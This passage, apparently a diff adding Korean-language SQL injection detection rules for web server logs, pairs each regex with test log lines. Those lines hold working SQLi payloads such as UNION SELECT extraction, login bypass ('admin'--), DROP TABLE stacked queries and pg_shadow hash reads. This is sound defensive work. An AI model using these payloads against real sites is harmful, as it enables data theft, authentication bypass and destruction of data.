@@ -1,0 +1,483 @@
+# 웹 공격: SQL/NoSQL 인젝션
+# SelS 자체 작성 규칙 (공개된 공격 기법 설명을 바탕으로 직접 작성)
+area: web-attack
+defaults:
+  logsource: {category: webserver}
+  tags: [attack.initial_access, attack.t1190]
+rules:
+- key: wa-sqli-union-select
+  title: UNION SELECT 구문을 이용한 SQL 인젝션
+  description: 주소 파라미터에 UNION SELECT 를 붙여 다른 테이블의 데이터를 화면에 함께 끌어내려는 시도. 회원정보 같은 DB 내용이 그대로 유출될 수 있다.
+  level: high
+  detection:
+    sel: {c-uri|re: '(?i)\bunion(\s+|/\*.*?\*/)+(all(\s+|/\*.*?\*/)+|distinct\s+)?select(\s+|/\*.*?\*/)*(null|\d|@@|0x|char\s*\(|concat|group_concat|''|\"|\(|\*|version|database|user)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /item?id=1%20UNION%20SELECT%201,2,3-- HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /item?id=-5+union+all+select+null,null,version()-- HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /news?id=1%2520union%2520select%2520@@version HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /search?q=trade+union+select+committee HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /board?title=%EB%85%B8%EB%8F%99%EC%A1%B0%ED%95%A9+union+select+members HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-sqli-order-by-column-probe
+  title: ORDER BY 숫자로 컬럼 개수를 알아내려는 SQL 인젝션 사전 탐색
+  description: 파라미터 뒤에 ORDER BY 10-- 처럼 숫자를 바꿔 가며 붙여 오류가 나는 지점을 찾는 행위. UNION 공격 직전에 표 구조를 파악하는 단계다.
+  level: medium
+  detection:
+    sel: {cs-uri-query|re: '(?i)[''\")\d]\s*order\s+by\s+\d{1,3}\s*(--|#|/\*|;)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /item?id=1''+ORDER+BY+12--+- HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /goods?no=3%20order%20by%205%23 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /list?sort=price&order=asc HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /list?q=order+by+date HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-sqli-error-extractvalue
+  title: extractvalue 함수 오류를 이용한 SQL 인젝션
+  description: MySQL 의 extractvalue 함수에 일부러 잘못된 XML 경로를 넣어, 오류 메시지 안에 DB 정보가 찍혀 나오게 만드는 기법.
+  level: high
+  detection:
+    sel: {c-uri|re: '(?i)extractvalue\s*\(.{0,40}(0x7e|concat|select|''~'')'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /view?id=1+and+extractvalue(1,concat(0x7e,(select+user()),0x7e)) HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=extractvalue+function+manual HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-sqli-error-updatexml
+  title: updatexml 함수 오류를 이용한 SQL 인젝션
+  description: MySQL 의 updatexml 함수 오류 메시지에 DB 이름·계정 정보를 끼워 넣어 빼내려는 시도.
+  level: high
+  detection:
+    sel: {c-uri|re: '(?i)updatexml\s*\(.{0,40}(0x7e|concat|select|''~'')'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /view?id=1''+and+updatexml(1,concat(0x7e,database()),1)--+ HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=updatexml+usage HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-sqli-error-floor-rand
+  title: floor(rand()) 중복 키 오류를 이용한 SQL 인젝션
+  description: count(*), floor(rand(0)*2) 와 group by 를 함께 써서 '중복 항목' 오류를 일으키고 그 메시지로 데이터를 빼내는 MySQL 기법.
+  level: high
+  detection:
+    sel: {c-uri|re: '(?i)floor\s*\(\s*rand\s*\(\s*0?\s*\)\s*\*\s*2\s*\)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /p?id=1+and(select+1+from(select+count(*),concat(version(),floor(rand(0)*2))x+from+information_schema.tables+group+by+x)a) HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /calc?expr=rand()*2 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-sqli-error-type-conversion
+  title: 형 변환 오류를 이용한 SQL 인젝션 (MSSQL/PostgreSQL)
+  description: convert(int, ...) 나 cast(... as int) 로 문자열 정보를 숫자로 바꾸게 해 오류 메시지에 DB 버전·이름이 드러나게 하는 기법.
+  level: high
+  detection:
+    sel: {c-uri|re: '(?i)(convert\s*\(\s*int\s*,|cast\s*\()\s*\(?\s*(@@version|db_name\s*\(|user_name\s*\(|system_user|current_database\s*\(|version\s*\(|\(?\s*select\s)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /a.asp?id=1+and+1=convert(int,@@version)-- HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /p?id=1+and+1=cast((select+current_database())+as+int)-- HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /calc?q=convert+int+to+string HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /api/report?cast=actors HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-sqli-error-oracle-functions
+  title: 오라클 오류 유발 함수를 이용한 SQL 인젝션
+  description: ctxsys.drithsx.sn, utl_inaddr.get_host_name 같은 오라클 내장 함수에 질의를 넣어 오류 메시지로 데이터를 빼내는 기법.
+  level: high
+  detection:
+    sel: {c-uri|re: '(?i)(ctxsys\.drithsx\.sn|ctxsys\.ctx_report|dbms_xdb_version\.checkin|xmltype\s*\(\s*chr\s*\()'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /item?id=1+and+1=ctxsys.drithsx.sn(1,(select+user+from+dual)) HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /search?q=oracle+ctxsys+schema HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-sqli-time-sleep
+  title: sleep() 지연을 이용한 블라인드 SQL 인젝션
+  description: 파라미터에 sleep(5) 같은 지연 함수를 넣어 응답이 늦어지는지로 참/거짓을 판단하는 MySQL 공격. 화면에 결과가 안 보여도 데이터를 한 글자씩 빼낼 수 있다.
+  level: high
+  detection:
+    sel: {c-uri|re: '(?i)(\b(and|or|xor|select|if|rlike)\b|[''\"|;(])[^&]{0,40}\bsleep\s*\(\s*\d+(\.\d+)?\s*\)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /item?id=1''+and+sleep(5)--+ HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /item?id=1+AND+(SELECT+1+FROM+(SELECT(SLEEP(10)))a) HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /q?x=if(1=1,sleep(3),0) HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /shop?q=sleep+mask HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /help?topic=sleep(5)+settings HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-sqli-time-benchmark
+  title: benchmark() 반복 실행을 이용한 블라인드 SQL 인젝션
+  description: MySQL benchmark 함수로 계산을 수백만 번 반복시켜 응답 지연을 만들고, 그 지연으로 데이터를 추측하는 기법.
+  level: high
+  detection:
+    sel: {c-uri|re: '(?i)benchmark\s*\(\s*\d{4,}\s*,'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /p?id=1+and+benchmark(5000000,md5(1)) HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /blog?q=benchmark+results+2026 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /cpu?test=benchmark(3) HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-sqli-time-pg-sleep
+  title: pg_sleep() 지연을 이용한 PostgreSQL 블라인드 SQL 인젝션
+  description: PostgreSQL 의 pg_sleep 함수로 응답을 일부러 늦춰 주입 가능 여부와 데이터를 알아내는 시도.
+  level: high
+  detection:
+    sel: {c-uri|re: '(?i)pg_sleep(_for)?\s*\(\s*[''\d]'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /api/item?id=1;select+pg_sleep(5)-- HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /a?id=1''||pg_sleep(10)-- HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs/pg_sleep.html HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-sqli-time-waitfor-delay
+  title: WAITFOR DELAY 를 이용한 MSSQL 블라인드 SQL 인젝션
+  description: MSSQL 의 WAITFOR DELAY '0:0:5' 구문으로 응답을 지연시켜 취약 여부와 데이터를 알아내는 시도.
+  level: high
+  detection:
+    sel: {c-uri|re: '(?i)waitfor\s+(delay|time)\s+''\d{1,2}:\d{1,2}'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /a.aspx?id=1;WAITFOR+DELAY+''0:0:5''-- HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /faq?q=waitfor+delay+%EC%98%A4%EB%A5%98 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-sqli-time-oracle-dbms
+  title: dbms_pipe/dbms_lock 지연을 이용한 오라클 블라인드 SQL 인젝션
+  description: 오라클의 dbms_pipe.receive_message 나 dbms_lock.sleep 으로 응답을 늦춰 데이터를 추측하는 기법.
+  level: high
+  detection:
+    sel: {c-uri|re: '(?i)(dbms_pipe\.receive_message|dbms_lock\.sleep|dbms_session\.sleep)\s*\('}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /item?id=1+and+1=dbms_pipe.receive_message((''a''),10) HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?page=dbms_pipe HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-sqli-stacked-query
+  title: 세미콜론으로 별도 SQL 문을 이어 붙이는 스택 쿼리 인젝션
+  description: 파라미터 끝에 ; 를 넣고 DROP TABLE, INSERT INTO, 사용자 생성 같은 새 SQL 문을 실행시키려는 시도. 데이터 삭제·변조로 이어질 수 있다.
+  level: high
+  detection:
+    sel: {c-uri|re: '(?i)[''\")\d]\s*;\s*(drop\s+(table|database)\s|truncate\s+table\s|insert\s+into\s|delete\s+from\s|update\s+\w+\s+set\s|create\s+(table|user|login)\s|alter\s+(table|user|login)\s|declare\s+@|exec(ute)?\s+(master|sp_|xp_)|shutdown\b)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /item?id=1;DROP+TABLE+users-- HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /a?id=5'';insert+into+admins+values(''x'',''y'')-- HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /board?title=%ED%9A%8C%EC%9D%98;%20drop%20by%20later HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /api/docs?q=delete+from+cart HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-sqli-tautology-quoted
+  title: 따옴표 문자열 항상-참 조건 ('1'='1) SQL 인젝션
+  description: 로그인·검색 파라미터에 ' or '1'='1 처럼 항상 참인 조건을 넣어 인증을 우회하거나 모든 행을 조회하려는 시도.
+  level: high
+  detection:
+    sel: {c-uri|re: '(?i)[''\"]\s*\)*\s*(or|\|\||and|&&)\s+\(*[''\"]?(\w{1,10})[''\"]?\s*(=|like)\s*[''\"]?\2\b'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /login?user=admin''+or+''1''=''1&pw=x HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /search?q=x%22%20or%20%22a%22=%22a HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /search?q=rock+''n''+roll HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /search?q=%27%ED%95%9C%EA%B8%80%27+or+%27english%27 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-sqli-tautology-numeric
+  title: 숫자 항상-참 조건 (or 1=1) SQL 인젝션
+  description: 숫자형 파라미터 뒤에 or 1=1 같은 항상 참인 조건을 붙여 조회 조건을 무력화하려는 시도.
+  level: high
+  detection:
+    sel: {c-uri|re: '(?i)=\s*-?\d*[''\"]?\s*\)*\s+(or|\|\|)\s+\(*(\d+)\s*=\s*\2\b'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /item?id=1+or+1=1-- HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /item?id=-1%20OR%202=2 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /calc?expr=1+or+2 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /list?page=2&size=20 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-sqli-boolean-false-probe
+  title: and 1=2 같은 참/거짓 비교로 하는 블라인드 SQL 인젝션 탐색
+  description: 같은 주소에 and 1=1 과 and 1=2 를 번갈아 붙여 화면 차이로 SQL 주입 여부를 확인하는 사전 탐색.
+  level: medium
+  detection:
+    sel: {c-uri|re: '(?i)(\d|[''\"])\s*\)*\s+and\s+\(*(\d+)\s*=\s*(?!\2\b)\d+\s*(--|#|$|&|\))'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /item?id=10+and+1=2 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /item?id=10''+AND+3=4--+ HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /search?q=rock+and+roll HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /calc?q=1+and+1 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-sqli-blind-substring
+  title: substring/ascii 로 한 글자씩 데이터를 빼내는 블라인드 SQL 인젝션
+  description: ascii(substring((select ...),1,1))>64 처럼 데이터를 한 글자씩 비교해 알아내는 자동화 공격의 흔적.
+  level: high
+  detection:
+    sel: {c-uri|re: '(?i)\b(ascii|ord|unicode)\s*\(\s*(substr|substring|mid|left|right)\s*\(|\b(substr|substring|mid)\s*\(\s*\(\s*select\b'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /item?id=1+and+ascii(substring((select+database()),1,1))>100 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=ascii+table HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /api/text?fn=substring HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-sqli-quote-comment-truncation
+  title: 따옴표 뒤 주석으로 나머지 SQL 을 잘라내는 인증 우회
+  description: 아이디에 admin'-- 처럼 따옴표와 주석 기호를 넣어 비밀번호 확인 부분을 무시하게 만드는 로그인 우회 시도.
+  level: high
+  detection:
+    sel: {cs-uri-query|re: '(?i)\w[''\"]\s*\)*\s*(--[\s-]|--$|--&|#|;\s*--)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /login?user=admin''--+&pw=1 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /login?id=admin%27%29%23&pw=a HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /search?q=O''Brien HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /board?title=%EC%B2%A0%EC%88%98''s+blog--+%ED%9B%84%EA%B8%B0 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-sqli-information-schema
+  title: information_schema 로 DB 구조를 조회하는 SQL 인젝션
+  description: MySQL/PostgreSQL/MSSQL 의 information_schema 표를 조회해 어떤 테이블·컬럼이 있는지 알아내는 행위. 본격적인 데이터 탈취 직전 단계다.
+  level: high
+  detection:
+    sel: {c-uri|re: '(?i)information_schema\s*\.\s*(tables|columns|schemata|processlist|user_privileges|routines)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /p?id=-1+union+select+table_name+from+information_schema.tables-- HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs/information_schema-guide.html HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-sqli-mssql-system-tables
+  title: MSSQL 시스템 테이블(sysobjects 등) 조회 SQL 인젝션
+  description: sysobjects, sys.tables, master..sysdatabases 같은 MSSQL 시스템 표를 조회해 DB 목록·테이블 구조를 알아내는 시도.
+  level: high
+  detection:
+    sel: {c-uri|re: '(?i)\bfrom\s+(sysobjects|syscolumns|sys\.(tables|objects|columns|databases|sql_logins)|master\s*\.\.?\s*(dbo\.)?sysdatabases)\b'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /a.asp?id=1+union+select+name,null+from+sysobjects+where+xtype=''U''-- HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /a.asp?id=1;select+name+from+master..sysdatabases HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=sysobjects+explained HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-sqli-oracle-dictionary
+  title: 오라클 데이터 사전(all_tables 등) 조회 SQL 인젝션
+  description: all_tables, user_tab_columns, v$version 같은 오라클 시스템 뷰를 조회해 DB 구조와 버전을 알아내는 시도.
+  level: high
+  detection:
+    sel: {c-uri|re: '(?i)\bfrom\s+(all_tables|user_tables|all_tab_columns|user_tab_columns|dba_users|all_users|v\$version|dba_tables)\b'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /item?id=1''+union+select+table_name,null+from+all_tables-- HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /help?q=all_tables+view HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-sqli-sqlite-pg-catalog
+  title: SQLite/PostgreSQL 시스템 카탈로그 조회 SQL 인젝션
+  description: sqlite_master 나 pg_catalog, pg_shadow 를 조회해 테이블 구조와 계정 해시를 알아내려는 시도.
+  level: high
+  detection:
+    sel: {c-uri|re: '(?i)\b(from\s+sqlite_(master|schema)|pg_catalog\.\w+|from\s+pg_(shadow|user|tables|database|authid))\b'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /api?id=1+union+select+sql,2+from+sqlite_master-- HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /api?id=1+union+select+usename,passwd+from+pg_shadow-- HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs/sqlite_master.html HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-sqli-inline-comment-evasion
+  title: SQL 키워드 사이 주석(/**/)으로 필터를 피하는 인젝션
+  description: UNION/**/SELECT 처럼 공백 대신 주석을 넣어 보안 필터를 빠져나가려는 SQL 인젝션 변형.
+  level: high
+  detection:
+    sel: {c-uri|re: '(?i)\b(union|select|from|where|and|or|order|having)/\*.{0,20}?\*/\s*(select|from|all|union|where|\d|null|\(|concat|and|or)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /item?id=1/**/union/**/select/**/1,2 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /item?id=1''/**/or/**/1=1-- HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /static/app.min.js?v=/**/ HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=css+comment+/*+example+*/ HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-sqli-mysql-versioned-comment
+  title: MySQL 버전 주석(/*!...*/)을 이용한 필터 우회 인젝션
+  description: /*!50000UNION*/ 처럼 MySQL 만 실행하는 특수 주석에 SQL 키워드를 숨겨 웹 방화벽을 피하는 기법.
+  level: high
+  detection:
+    sel: {c-uri|re: '(?i)/\*!\d{0,5}\s*(union|select|and|or|from|where|concat|order|sleep|having)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /item?id=1+/*!50000UnIoN*/+/*!50000SeLeCt*/+1,2 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /static/lib.js?banner=/*!+license+*/ HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-sqli-hex-string
